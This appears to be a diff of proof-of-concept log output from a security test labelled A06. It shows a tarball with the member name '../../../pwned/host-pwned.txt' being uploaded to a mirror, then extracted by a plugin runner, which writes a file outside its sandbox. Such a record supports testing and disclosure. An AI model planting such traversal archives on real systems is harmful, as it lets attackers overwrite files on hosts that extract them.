@@ -1,10 +1,8 @@
-== PoC A06: build traversal tarball ==
-{"bytes":153,"stored":"deploy-runner-utils.tar.gz"}
-
-== PoC A06: runner downloads and extracts (traversal triggers here) ==
-[runner] downloaded 153 bytes from deploy-runner-utils.tar.gz
+== A06: publish a tarball with a path-traversal member
+member name: '../../../pwned/host-pwned.txt'
+mirror upload deploy-runner-utils.tar.gz: HTTP 201
+== A06: the runner downloads and extracts it
+[runner] downloaded 131 bytes from deploy-runner-utils.tar.gz
 [runner] extracted 1 members into /tmp/plugins/deploy-runner-utils
-members written: ['../../../pwned/host-pwned.txt']
-PoC A06: file written outside plugin dir: /pwned/host-pwned.txt
-
-PoC A06: Zip-Slip escape from plugin sandbox: SUCCESS
+LEAK True
+SUCCESS: file written outside the plugin directory (/pwned/host-pwned.txt)
